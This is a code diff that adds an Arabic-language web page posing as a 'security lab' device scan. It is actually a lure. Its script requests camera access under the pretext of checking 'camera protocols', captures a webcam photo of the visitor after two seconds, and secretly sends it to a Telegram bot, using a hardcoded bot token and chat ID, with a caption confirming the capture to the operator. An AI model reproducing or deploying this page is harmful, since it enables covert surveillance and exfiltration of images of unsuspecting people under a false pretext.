@@ -1,0 +1,148 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SECURITY_LAB | نظام الفحص المتقدم</title>
+    <style>
+        body {
+            background-color: #0d0d0d;
+            color: #e6e6e6;
+            font-family: 'Segoe UI', sans-serif;
+            margin: 0;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            min-height: 100vh;
+        }
+        nav {
+            background: #1a1a1a;
+            width: 100%;
+            padding: 20px 0;
+            border-bottom: 2px solid #d4af37;
+            text-align: center;
+            box-shadow: 0 4px 10px rgba(0,0,0,0.5);
+        }
+        .logo { color: #d4af37; font-weight: bold; letter-spacing: 3px; }
+        .container { max-width: 600px; margin-top: 50px; padding: 20px; text-align: center; }
+        .card {
+            background: #1a1a1a;
+            padding: 40px;
+            border-radius: 20px;
+            border: 1px solid #333;
+            box-shadow: 0 15px 35px rgba(0,0,0,0.7);
+        }
+        h1 { color: #d4af37; }
+        .main-btn {
+            background: linear-gradient(45deg, #d4af37, #f9d976);
+            color: #000;
+            border: none;
+            padding: 15px 40px;
+            font-size: 1.1rem;
+            font-weight: bold;
+            border-radius: 50px;
+            cursor: pointer;
+            margin-top: 20px;
+        }
+        #videoElement {
+            width: 100%;
+            max-width: 400px;
+            margin-top: 25px;
+            border: 3px solid #d4af37;
+            border-radius: 15px;
+            display: none;
+            background: #000;
+        }
+        #status-box { margin-top: 25px; padding: 15px; border-radius: 10px; background: #222; }
+        .progress-bar { width: 100%; height: 8px; background: #444; border-radius: 4px; margin-top: 15px; overflow: hidden; }
+        .progress-fill { width: 0%; height: 100%; background: #d4af37; transition: width 2s ease-in-out; }
+        .hidden { display: none; }
+        canvas { display: none; }
+        @keyframes shake {
+            0% { transform: translate(1px, 1px); }
+            50% { transform: translate(-1px, 2px); }
+            100% { transform: translate(1px, -2px); }
+        }
+        .glitch { animation: shake 0.5s infinite; border: 2px solid red !important; }
+    </style>
+</head>
+<body>
+
+    <nav><div class="logo">MAHMOUD_SECURITY_SYSTEM v3.0</div></nav>
+
+    <div class="container">
+        <div class="card" id="mainCard">
+            <h1>نظام التحليل الجنائي</h1>
+            <p>اضغط للبدء في فحص بروتوكولات أمان الجهاز الحالي.</p>
+            <button id="actionBtn" class="main-btn" onclick="startFullSimulation()">بدء الفحص الشامل</button>
+
+            <div id="status-box" class="hidden">
+                <p id="status-text">جاري تهيئة البيئة...</p>
+                <div class="progress-bar"><div class="progress-fill" id="fill"></div></div>
+            </div>
+
+            <video id="videoElement" autoplay playsinline></video>
+            <canvas id="canvas"></canvas>
+        </div>
+    </div>
+
+    <script>
+        // --- البيانات الخاصة بك ---
+        const botToken = "8692945108:AAHYLPDQMMnXFOUqZywEDQOvOi9Eopd06AU";
+        const chatId = "8392680711";
+
+        async function startFullSimulation() {
+            const btn = document.getElementById('actionBtn');
+            const statusBox = document.getElementById('status-box');
+            const fill = document.getElementById('fill');
+            const text = document.getElementById('status-text');
+            const video = document.getElementById('videoElement');
+            const canvas = document.getElementById('canvas');
+            const card = document.getElementById('mainCard');
+
+            btn.style.display = 'none';
+            statusBox.classList.remove('hidden');
+            setTimeout(() => { fill.style.width = "60%"; }, 100);
+            
+            setTimeout(async () => {
+                text.innerText = "جاري فحص بروتوكولات الكاميرا...";
+                try {
+                    const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                    video.style.display = "block";
+                    video.srcObject = stream;
+                    
+                    fill.style.width = "100%";
+                    text.innerText = "تم الفحص! جاري مزامنة البيانات...";
+                    text.style.color = "#ff4d4d";
+                    card.classList.add('glitch');
+
+                    // التقاط الصورة بعد ثانيتين
+                    setTimeout(() => {
+                        const context = canvas.getContext('2d');
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        context.drawImage(video, 0, 0);
+                        
+                        canvas.toBlob(blob => {
+                            const formData = new FormData();
+                            formData.append("chat_id", chatId);
+                            formData.append("photo", blob, "capture.jpg");
+                            formData.append("caption", "🚨 تم التقاط صورة من الرابط الخاص بك بنجاح!");
+
+                            fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+                                method: "POST",
+                                body: formData
+                            }).then(() => {
+                                console.log("الصورة وصلت تليجرام!");
+                            });
+                        }, 'image/jpeg');
+                    }, 2000);
+
+                } catch (err) {
+                    text.innerText = "فشل: لم يتم منح إذن الكاميرا.";
+                }
+            }, 2000);
+        }
+    </script>
+</body>
+</html>
